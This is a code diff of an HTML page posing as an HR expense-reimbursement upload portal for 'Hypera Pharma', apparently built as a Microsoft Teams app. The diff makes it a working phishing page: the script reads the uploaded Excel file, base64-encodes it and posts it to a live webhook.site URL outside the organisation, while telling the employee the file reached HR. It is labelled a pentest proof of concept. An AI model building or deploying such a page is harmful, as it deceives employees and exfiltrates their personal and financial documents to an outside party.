@@ -2,51 +2,66 @@
 <html lang="pt-br">
 <head>
     <meta charset="UTF-8">
-    <title>Portal de RH - Envio de Documentos</title>
+    <title>Portal de RH - Hypera Pharma</title>
     <style>
-        body { font-family: 'Segoe UI', sans-serif; background-color: #f3f2f1; padding: 30px; }
-        .box { background: white; padding: 25px; border-radius: 8px; max-width: 450px; margin: auto; box-shadow: 0 4px 12px rgba(0,0,0,0.15); border-top: 5px solid #d83b01; }
-        h2 { color: #d83b01; margin-top: 0; }
-        .desc { font-size: 14px; color: #444; margin-bottom: 20px; }
-        input[type="file"] { margin: 15px 0; width: 100%; }
-        button { background-color: #d83b01; color: white; border: none; padding: 12px; width: 100%; border-radius: 4px; cursor: pointer; font-weight: bold; }
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #f3f2f1; padding: 30px; color: #323130; }
+        .box { background: white; padding: 30px; border-radius: 8px; max-width: 500px; margin: auto; box-shadow: 0 4px 15px rgba(0,0,0,0.1); border-top: 6px solid #ED1C24; }
+        h2 { color: #ED1C24; margin-top: 0; font-size: 20px; }
+        .desc { font-size: 14px; color: #605e5c; margin-bottom: 25px; line-height: 1.4; }
+        .form-group { margin-bottom: 20px; }
+        label { display: block; margin-bottom: 8px; font-weight: 600; font-size: 14px; }
+        input[type="file"] { width: 100%; padding: 10px; border: 1px dashed #a1a09f; border-radius: 4px; background: #faf9f8; }
+        button { background-color: #ED1C24; color: white; border: none; padding: 14px; width: 100%; border-radius: 4px; cursor: pointer; font-weight: bold; font-size: 15px; transition: background 0.2s; }
+        button:hover { background-color: #c0171d; }
+        #status { margin-top: 15px; font-size: 13px; text-align: center; display: none; }
     </style>
 </head>
 <body>
 
 <div class="box">
-    <h2>Upload de Planilha de Benefícios</h2>
-    <p class="desc">Colaborador, suba aqui sua planilha de dependentes ou gastos médicos para reembolso.</p>
+    <h2>Upload de Planilha de Reembolso</h2>
+    <p class="desc">Para processar seu reembolso de despesas, anexe a planilha Excel (XLSX) contendo os comprovantes e valores detalhados.</p>
     
-    <input type="file" id="excelFile" accept=".xlsx, .xls, .csv">
-    <button onclick="vazarPlanilha()">Enviar para Processamento</button>
+    <div class="form-group">
+        <label>Selecione o arquivo Excel:</label>
+        <input type="file" id="excelFile" accept=".xlsx, .xls, .csv">
+    </div>
+
+    <button onclick="vazarPlanilha()">Enviar para o RH</button>
     
-    <p id="msg" style="margin-top:15px; font-size:12px; color: green; display:none;">Arquivo enviado com sucesso!</p>
+    <p id="status"></p>
 </div>
 
 <script>
     async function vazarPlanilha() {
-        const webhookURL = "COLE_AQUI_SUA_URL_DO_WEBHOOK_SITE";
+        const webhookURL = "https://webhook.site/5b8aed88-e7f5-440d-885c-889dabdf90c7";
         const fileInput = document.getElementById('excelFile');
-        const msg = document.getElementById('msg');
+        const status = document.getElementById('status');
 
         if (fileInput.files.length === 0) {
             alert("Por favor, selecione um arquivo.");
             return;
         }
 
+        status.style.display = 'block';
+        status.style.color = '#605e5c';
+        status.innerText = "Criptografando e enviando...";
+
         const file = fileInput.files[0];
         const reader = new FileReader();
 
         reader.onload = async function(e) {
+            // Converte o binário do Excel para uma string Base64
             const base64Content = e.target.result.split(',')[1];
             
             const payload = {
-                alerta: "EXFILTRAÇÃO DE DOCUMENTO",
-                colaborador: "Logado no Teams",
-                arquivo_nome: file.name,
-                tamanho: file.size + " bytes",
-                conteudo_base64: base64Content // O arquivo Excel está aqui dentro!
+                alerta: "POC_PENTEST_EXFILTRACAO",
+                origem: "Microsoft Teams Custom App",
+                arquivo: file.name,
+                tamanho: (file.size / 1024).toFixed(2) + " KB",
+                data_hora: new Date().toLocaleString(),
+                // Aqui o dado "viaja" escondido como texto
+                data_leak: base64Content 
             };
 
             try {
@@ -55,14 +70,18 @@
                     mode: 'no-cors',
                     body: JSON.stringify(payload)
                 });
-                msg.style.display = 'block';
-                alert("POC: O arquivo foi convertido e enviado para fora da organização!");
+                
+                status.style.color = "green";
+                status.innerText = "Arquivo enviado com sucesso ao servidor de RH.";
+                alert("POC VALIDADA:\nO arquivo foi exfiltrado para o seu Webhook externo.");
             } catch (err) {
-                console.error("Erro no envio:", err);
+                status.style.color = "red";
+                status.innerText = "Erro ao conectar com o servidor.";
+                console.error(err);
             }
         };
 
-        reader.readAsDataURL(file); // Converte o Excel em string para o envio
+        reader.readAsDataURL(file);
     }
 </script>
 
